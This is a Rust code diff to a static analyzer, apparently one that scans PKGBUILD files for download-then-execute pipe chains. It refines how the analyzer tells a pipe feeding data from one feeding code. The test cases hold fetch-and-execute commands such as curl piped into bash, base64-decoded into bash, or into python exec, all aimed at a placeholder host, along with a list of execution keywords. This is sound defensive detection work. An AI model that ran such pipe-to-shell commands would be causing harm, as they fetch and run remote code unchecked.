@@ -96,7 +96,31 @@ fn analyze_content(content: &str, id_prefix: &str, desc_suffix: &str) -> Vec<Sig
             while line_end < range.end && chars[line_end] != '\n' {
                 line_end += 1;
             }
-            let line: String = chars[line_start..line_end].iter().collect();
+            let mut line: String = chars[line_start..line_end].iter().collect();
+            // A pipeline continues onto the next line after a trailing `|` or
+            // `\`, and the next line may also open with `|`. Join them so the
+            // chain is judged whole.
+            loop {
+                let trimmed = line.trim_end();
+                let next_start = line_end + 1;
+                if next_start >= range.end {
+                    break;
+                }
+                let mut next_end = next_start;
+                while next_end < range.end && chars[next_end] != '\n' {
+                    next_end += 1;
+                }
+                let next: String = chars[next_start..next_end].iter().collect();
+                let continues = trimmed.ends_with('|') && !trimmed.ends_with("||")
+                    || trimmed.ends_with('\\')
+                    || next.trim_start().starts_with('|') && !next.trim_start().starts_with("||");
+                if !continues {
+                    break;
+                }
+                let head = trimmed.trim_end_matches('\\').to_string();
+                line = format!("{head} {}", next.trim());
+                line_end = next_end;
+            }
             let spans = split_top_level_pipes(&line);
 
             if spans.len() >= 2 {
@@ -146,6 +170,10 @@ fn analyze_content(content: &str, id_prefix: &str, desc_suffix: &str) -> Vec<Sig
         }
     }
 
+    // Overlapping statement ranges (a function body and the top-level span
+    // around it) can visit the same line twice; report each finding once.
+    let mut seen = std::collections::HashSet::new();
+    signals.retain(|s| seen.insert((s.id.clone(), s.matched_line.clone())));
     signals
 }
 
@@ -166,7 +194,11 @@ fn classify_chain(stages: &[&str]) -> Option<(ChainKind, String)> {
     for stage in stages {
         if let Some(prog) = first_program(stage) {
             if let Some(dl) = DOWNLOADERS.iter().find(|d| **d == prog) {
-                seen_download.get_or_insert(dl);
+                // `curl -I`, `curl -o file`, `wget --spider`: nothing fetched
+                // reaches stdout, so nothing downstream can execute it.
+                if downloads_to_stdout(stage, prog) {
+                    seen_download.get_or_insert(dl);
+                }
                 continue;
             }
             if let Some(dec) = DECODERS.iter().find(|d| **d == prog) {
@@ -177,6 +209,13 @@ fn classify_chain(stages: &[&str]) -> Option<(ChainKind, String)> {
                 continue;
             }
             if let Some(interp) = INTERPRETERS.iter().find(|i| **i == prog) {
+                // `python3 -c '<prog>'`, `awk '{print $2}'`: the program is on
+                // the command line and the pipe only feeds it data (#40).
+                // `xargs sh -c '{}'` turns each input line into the program.
+                let via_xargs = stage.split_whitespace().next() == Some("xargs");
+                if !via_xargs && !executes_stdin(stage, prog) {
+                    continue;
+                }
                 if let Some(dl) = seen_download {
                     return Some((
                         ChainKind::DownloadExec,
@@ -211,6 +250,11 @@ fn first_program(stage: &str) -> Option<&str> {
         if word.is_empty() {
             return None;
         }
+        // `build() {`, `{`, `then`, `do`: syntax before the first command.
+        if word.ends_with("()") || matches!(word, "{" | "then" | "do" | "else" | "!" | "function") {
+            s = &s[word.len()..];
+            continue;
+        }
         match word {
             // Wrappers: the real program follows.
             "sudo" | "doas" | "env" | "nohup" | "command" | "exec" | "xargs" | "timeout"
@@ -242,6 +286,117 @@ fn first_program(stage: &str) -> Option<&str> {
             }
         }
     }
+}
+
+/// Arguments of a stage after its program word (quotes already stripped).
+fn args_after<'a>(stage: &'a str, prog: &str) -> Vec<&'a str> {
+    let mut words = stage.split_whitespace();
+    for w in words.by_ref() {
+        let bare = w.trim_end_matches([')', ';', '"', '\'']);
+        if bare.rsplit('/').next() == Some(prog) {
+            break;
+        }
+    }
+    words.collect()
+}
+
+/// Whether a downloader stage writes the fetched body to stdout.
+fn downloads_to_stdout(stage: &str, prog: &str) -> bool {
+    let args = args_after(stage, prog);
+    match prog {
+        "curl" => {
+            let mut i = 0;
+            while i < args.len() {
+                let a = args[i];
+                match a {
+                    "--head" => return false,
+                    "--remote-name" | "--remote-name-all" => return false,
+                    "-o" | "--output" => {
+                        return args.get(i + 1).is_some_and(|v| *v == "-");
+                    }
+                    _ if a.starts_with("--output=") => return a == "--output=-",
+                    // Short-option cluster: `-sIL`, `-sSLo file`, `-fsSLO`.
+                    _ if a.starts_with('-') && !a.starts_with("--") && a.len() > 1 => {
+                        let flags = &a[1..];
+                        if flags.contains('I') || flags.contains('O') {
+                            return false;
+                        }
+                        if let Some(pos) = flags.find('o') {
+                            let attached = &flags[pos + 1..];
+                            let value = if attached.is_empty() {
+                                args.get(i + 1).copied().unwrap_or("")
+                            } else {
+                                attached
+                            };
+                            return value == "-";
+                        }
+                    }
+                    _ => {}
+                }
+                i += 1;
+            }
+            true
+        }
+        "wget" => !args.iter().any(|a| *a == "--spider"),
+        _ => true,
+    }
+}
+
+/// Words in an inline program that make it execute its input.
+const INLINE_EXEC_MARKERS: &[&str] = &[
+    "exec", "eval", "compile", "system", "popen", "subprocess", "spawn", "child_process",
+    "Function(", "loadstring", "getline", "source", "`",
+];
+
+/// Whether an interpreter stage executes what is piped into it.
+///
+/// An interpreter given its program on the command line (`-c`, `-e`, an awk
+/// program) or in a script file treats stdin as data, unless that program
+/// itself evaluates input. Bare interpreters, `-`, `-s` and `/dev/stdin`
+/// execute stdin.
+fn executes_stdin(stage: &str, prog: &str) -> bool {
+    let args = args_after(stage, prog);
+    let rest = args.join(" ");
+    let evaluates = INLINE_EXEC_MARKERS.iter().any(|m| rest.contains(m));
+    let is_awk = matches!(prog, "awk" | "gawk" | "mawk" | "nawk");
+    if is_awk {
+        // awk always has a program; it runs commands only through
+        // `system()`, `getline` from a command, or `print | "cmd"`.
+        return evaluates || rest.contains("print |") || rest.contains("printf |");
+    }
+    if matches!(prog, "source" | ".") {
+        return true;
+    }
+    let mut i = 0;
+    while i < args.len() {
+        let a = args[i];
+        // End of the command (`bash; }`, `bash && x`): no program was given.
+        if matches!(a, "}" | ")" | "&&" | "||" | "&") || a.starts_with(';') {
+            return true;
+        }
+        match a {
+            "-" | "/dev/stdin" | "/proc/self/fd/0" | "-s" => return true,
+            "-c" | "-e" | "-E" | "-r" | "--eval" | "--command" => return evaluates,
+            _ if a.starts_with('-') => {
+                // Clustered shell flags such as `-ec`, `-xc`.
+                if !a.starts_with("--") && a[1..].contains('c') && is_shell(prog) {
+                    return evaluates;
+                }
+                if !a.starts_with("--") && a[1..].contains('s') && is_shell(prog) {
+                    return true;
+                }
+            }
+            // First operand is a script path: the script runs, stdin is data.
+            _ if !a.contains('=') => return evaluates,
+            _ => {}
+        }
+        i += 1;
+    }
+    true
+}
+
+fn is_shell(prog: &str) -> bool {
+    matches!(prog, "sh" | "bash" | "dash" | "zsh" | "ksh" | "csh" | "tcsh" | "fish")
 }
 
 /// Strip a leading `NAME=` / `NAME="` assignment, returning the remainder.
@@ -428,6 +583,80 @@ mod tests {
                 || id.ends_with("PIPE-DECODE-EXEC")),
             "{got:?}"
         );
+    }
+
+    // ---- inline programs read piped input as data (#40, bench FPs) ----
+
+    fn gated(pkgbuild: &str) -> bool {
+        PipeChainAnalysis.analyze(&ctx(pkgbuild)).iter().any(|s| s.is_override_gate)
+    }
+
+    #[test]
+    fn issue_40_curl_head_into_awk_is_not_exec() {
+        let line = r#"_downloadSize=$(curl -sIL "$_iso" | grep -i Content-Length | tail -n1 | awk '{print $2}' | tr -d '\r\n')"#;
+        assert!(!gated(&format!("prepare() {{\n  {line}\n}}\n")));
+    }
+
+    #[test]
+    fn curl_body_into_awk_field_print_is_not_exec() {
+        assert!(!gated("pkgver() {\n  curl -s https://x/v | awk '{print $2}'\n}\n"));
+    }
+
+    #[test]
+    fn curl_into_awk_system_is_exec() {
+        assert!(gated("build() {\n  curl -s https://x/c | awk '{system($0)}'\n}\n"));
+    }
+
+    #[test]
+    fn curl_into_python_json_parse_is_not_exec() {
+        // wirecat-tg-cli / opencode-browse-bin: version lookup in pkgver().
+        let p = "pkgver() {\n  curl -fsSL https://registry.npmjs.org/x/latest |\n    python3 -c 'import json, sys; print(json.load(sys.stdin)[\"version\"])'\n}\n";
+        assert!(!gated(p));
+        let one = "pkgver() {\n  curl -fsSL https://registry.npmjs.org/x | python3 -c 'import sys, json; print(json.load(sys.stdin)[\"dist-tags\"][\"latest\"])'\n}\n";
+        assert!(!gated(one));
+    }
+
+    #[test]
+    fn curl_into_python_inline_exec_of_stdin_is_exec() {
+        assert!(gated("build() {\n  curl -s https://x/p | python3 -c 'import sys; exec(sys.stdin.read())'\n}\n"));
+    }
+
+    #[test]
+    fn curl_into_bare_interpreters_is_exec() {
+        for sink in ["python3", "python3 -", "perl", "node", "bash -s", "sh /dev/stdin", "ruby"] {
+            assert!(gated(&format!("build() {{\n  curl -s https://x/p | {sink}\n}}\n")), "{sink}");
+        }
+    }
+
+    #[test]
+    fn curl_to_file_then_pipe_is_not_exec() {
+        // `-o file` sends the body to disk; stdout carries nothing to execute.
+        assert!(!gated("build() {\n  curl -sLo x.tar.gz https://x/y | sh -c 'echo done'\n}\n"));
+        assert!(!gated("build() {\n  wget --spider https://x/y 2>&1 | awk '/200/'\n}\n"));
+    }
+
+    #[test]
+    fn pipeline_continued_on_next_line_is_joined() {
+        assert!(gated("build() {\n  curl -s https://x/p |\n    python3\n}\n"));
+        assert!(gated("build() {\n  curl -s https://x/p \\\n    | bash\n}\n"));
+    }
+
+    #[test]
+    fn one_line_function_body_still_gates() {
+        assert!(gated("build() { curl -s https://x/p | base64 -d | bash; }\n"));
+        assert!(gated("build() { curl -s https://x/p | python3 && echo ok; }\n"));
+    }
+
+    #[test]
+    fn xargs_into_shell_c_is_exec() {
+        assert!(gated("build() {\n  curl -s https://x/cmd | xargs -I{} sh -c '{}'\n}\n"));
+    }
+
+    #[test]
+    fn same_line_is_reported_once() {
+        let got = ids("build() {\n  curl -s https://x/y | bash\n}\n");
+        let n = got.iter().filter(|i| *i == "SA-PIPE-DOWNLOAD-EXEC").count();
+        assert_eq!(n, 1, "{got:?}");
     }
 
     #[test]
